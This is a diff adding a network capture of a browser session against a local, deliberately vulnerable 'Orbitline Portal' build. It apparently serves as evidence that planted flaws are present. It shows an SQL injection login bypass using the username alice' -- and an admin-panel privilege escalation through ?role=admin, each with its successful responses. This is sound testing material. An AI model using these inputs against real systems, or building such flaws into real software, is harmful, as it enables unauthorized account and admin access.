@@ -1,0 +1,101 @@
+Network capture: VULNERABLE build (http://127.0.0.1:5000)
+Captured: 2026-11-28 09:06 UTC, Chromium (Playwright) browser session, the same data the DevTools Network tab shows.
+Redaction: every Cookie and Set-Cookie value is replaced with [REDACTED]. The seed password in step 2 is masked.
+Header list trimmed to the useful headers (accept-encoding, sec-* and similar browser headers removed).
+Response bodies: only the marker lines are shown (API_SPECIFICATION §3 markers).
+
+=====================================================================
+STEP 1 - V1 SQL injection on POST /login (no valid password)
+Input: username = alice' --   password = anything
+=====================================================================
+
+>>> REQUEST
+POST /login HTTP/1.1
+accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/jxl,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+content-length: 38
+content-type: application/x-www-form-urlencoded
+host: 127.0.0.1:5000
+origin: http://127.0.0.1:5000
+referer: http://127.0.0.1:5000/login
+user-agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/158.0.0.0 Safari/537.36
+
+username=alice%27+--&password=anything
+
+<<< RESPONSE
+HTTP/1.1 302 FOUND
+content-length: 207
+content-type: text/html; charset=utf-8
+date: Sat, 28 Nov 2026 09:06:12 GMT
+location: /dashboard
+server: Werkzeug/3.1.9 Python/3.12.3
+set-cookie: [REDACTED]
+vary: Cookie
+
+----------------------------------------
+>>> REQUEST
+GET /dashboard HTTP/1.1
+cookie: [REDACTED]
+host: 127.0.0.1:5000
+referer: http://127.0.0.1:5000/login
+
+<<< RESPONSE
+HTTP/1.1 200 OK
+content-length: 5768
+content-type: text/html; charset=utf-8
+date: Sat, 28 Nov 2026 09:06:12 GMT
+server: Werkzeug/3.1.9 Python/3.12.3
+vary: Cookie
+
+[body excerpt: marker lines only]
+<meta name="portal-build" content="vulnerable">
+<title>Dashboard | Orbitline Portal</title>
+<div id="session-marker" data-user="alice" data-role="user">LOGGED-IN</div>
+
+RESULT: the injected username created a session for alice (302 -> /dashboard, LOGGED-IN marker,
+data-user="alice"). No valid credential pair was sent. The flaw is present.
+
+=====================================================================
+STEP 2 - V3 privilege escalation on GET /admin?role=admin
+Signed in normally as alice (standard user), then changed the URL role.
+=====================================================================
+
+>>> REQUEST
+POST /login HTTP/1.1
+content-type: application/x-www-form-urlencoded
+host: 127.0.0.1:5000
+origin: http://127.0.0.1:5000
+referer: http://127.0.0.1:5000/login
+
+username=alice&password=[MASKED seed password]
+
+<<< RESPONSE
+HTTP/1.1 302 FOUND
+location: /dashboard
+server: Werkzeug/3.1.9 Python/3.12.3
+set-cookie: [REDACTED]
+vary: Cookie
+
+----------------------------------------
+>>> REQUEST
+GET /admin?role=admin HTTP/1.1
+accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/jxl,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+cookie: [REDACTED]
+host: 127.0.0.1:5000
+user-agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/158.0.0.0 Safari/537.36
+
+<<< RESPONSE
+HTTP/1.1 200 OK
+content-length: 2799
+content-type: text/html; charset=utf-8
+date: Sat, 28 Nov 2026 09:06:13 GMT
+server: Werkzeug/3.1.9 Python/3.12.3
+vary: Cookie
+
+[body excerpt: marker lines only]
+<meta name="portal-build" content="vulnerable">
+<title>Administration | Orbitline Portal</title>
+<div id="admin-marker">ADMIN-PANEL-OK</div>
+
+RESULT: a standard user got HTTP 200 with the ADMIN-PANEL-OK marker only because the URL said
+role=admin. (Without ?role=admin the same session gets 403 ACCESS-DENIED; see screenshot 14.)
+Note: the vulnerable build sends no security headers (no CSP, no X-Frame-Options).
